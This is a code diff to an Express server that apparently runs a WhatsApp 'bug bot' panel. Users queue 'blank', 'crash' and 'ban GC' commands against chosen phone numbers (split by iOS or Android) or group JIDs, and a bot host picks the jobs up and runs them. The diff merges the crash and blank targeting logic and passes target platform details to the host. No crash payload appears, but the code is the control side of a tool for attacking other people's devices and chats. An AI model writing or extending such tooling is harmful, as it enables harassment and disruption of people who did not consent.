@@ -302,24 +302,23 @@ app.get('/api/bug/job/:id', requireUser, (req, res) => {
 // group-list retrieval, or one ordinary "ban GC" text send to a selected group.
 app.post('/api/bug/command', requireUser, (req, res) => {
   if (req.user.kind !== 'bug') return res.status(403).json({ error: 'Pair Bug access required.' });
-  const action = String(req.body.action || '').toLowerCase();
+  const action = String(req.body.action || '').replace(/[^a-z]/gi, '').toLowerCase();
   const sessionName = String(req.body.sessionName || '');
   const owner = owners.bug.d[sessionName];
   if (!owner || owner.user !== req.user.name) return res.status(404).json({ error: 'Linked session not found.' });
   const snap = snaps.bug;
   if (!snap || Date.now() - snap.at >= SNAP_FRESH_MS || snap.map.get(sessionName) !== 'online')
     return res.status(409).json({ error: 'Your WhatsApp session is not online. Reconnect it and try again.' });
+
   const job = { kind: 'bug', user: req.user.name, jobType: 'command', action, sessionName, status: 'pending', createdAt: Date.now() };
+  const platform = String(req.body.platform || '').trim();
+  const targetType = String(req.body.targetType || '').toLowerCase();
+
   if (action === 'blank' || action === 'crash') {
-    const phone = String(req.body.phone || '').replace(/\D/g, '');
-    if (!/^\d{10,15}$/.test(phone)) return res.status(400).json({ error: 'Enter a valid phone number with country code.' });
-    job.phone = phone;
-  } else if (action === 'blank') {
-    const targetType = String(req.body.targetType || '').toLowerCase();
-    const platform = String(req.body.platform || '').trim();
     if (targetType === 'group' || platform.toLowerCase() === 'group') {
       const groupJid = String(req.body.groupJid || '').trim();
-      if (!/^[0-9]{1,30}(?:-[0-9]{1,30})?@g\.us$/.test(groupJid)) return res.status(400).json({ error: 'Choose a valid group JID ending in @g.us.' });
+      if (!/^[0-9]{1,30}(?:-[0-9]{1,30})?@g\.us$/.test(groupJid))
+        return res.status(400).json({ error: 'Enter a valid group JID ending in @g.us.' });
       job.targetType = 'group'; job.platform = 'Group'; job.groupJid = groupJid;
     } else {
       const phone = String(req.body.phone || '').replace(/\D/g, '');
@@ -327,15 +326,15 @@ app.post('/api/bug/command', requireUser, (req, res) => {
       if (!['ios','android'].includes(platform.toLowerCase())) return res.status(400).json({ error: 'Choose iOS, Android, or Group JID.' });
       job.targetType = 'phone'; job.platform = platform; job.phone = phone;
     }
-  } else if (action === 'crash') {
-    const phone = String(req.body.phone || '').replace(/\D/g, '');
-    if (!/^\d{9,15}$/.test(phone)) return res.status(400).json({ error: 'Enter a valid phone number with country code.' });
-    job.phone = phone;
   } else if (action === 'bangc') {
     const groupJid = String(req.body.groupJid || '').trim();
-    if (!/^[0-9]{1,30}(?:-[0-9]{1,30})?@g\.us$/.test(groupJid)) return res.status(400).json({ error: 'Choose a valid group JID ending in @g.us.' });
-    job.groupJid = groupJid;
-  } else if (action !== 'groupjid') return res.status(400).json({ error: 'Unsupported command.' });
+    if (!/^[0-9]{1,30}(?:-[0-9]{1,30})?@g\.us$/.test(groupJid))
+      return res.status(400).json({ error: 'Enter a valid group JID ending in @g.us.' });
+    job.targetType = 'group'; job.platform = 'Group'; job.groupJid = groupJid;
+  } else if (action !== 'groupjid') {
+    return res.status(400).json({ error: 'Unsupported command.' });
+  }
+
   const id = crypto.randomBytes(12).toString('hex');
   jobs.set(id, { ...job, id });
   res.status(202).json({ id, status: 'pending' });
@@ -352,7 +351,7 @@ app.get('/api/pending-jobs', requireHost, (req, res) => {
   const out = [];
   for (const [id, j] of jobs) if (j.status === 'pending' && j.kind === req.kind) {
     j.status = 'sent'; j.sentAt = Date.now();
-    if (j.jobType === 'command') out.push({ id, type: 'command', action: j.action, sessionName: j.sessionName, phone: j.phone || '', groupJid: j.groupJid || '' });
+    if (j.jobType === 'command') out.push({ id, type: 'command', action: j.action, sessionName: j.sessionName, targetType: j.targetType || '', platform: j.platform || '', phone: j.phone || '', groupJid: j.groupJid || '' });
     else out.push({ id, type: 'pair', phone: j.phone });
   }
   for (const c of commands[req.kind].splice(0)) out.push(c);
@@ -365,7 +364,7 @@ app.post('/api/job/:id/result', requireHost, (req, res) => {
     j.status = 'error'; j.error = String(req.body.error || 'Command failed.').slice(0, 200);
   } else {
     j.status = 'done';
-    if (j.jobType === 'command') j.result = req.body.result || { executed: true };
+    if (j.jobType === 'command') j.result = req.body.result || { success: true, message: 'Command completed by bot host.' };
     else {
       j.displayCode = String(req.body.displayCode || ''); j.sessionName = String(req.body.sessionName || '');
       if (j.sessionName) { owners[j.kind].d[j.sessionName] = { user: j.user, phone: j.phone, createdAt: Date.now(), seen: false }; owners[j.kind].save(); }
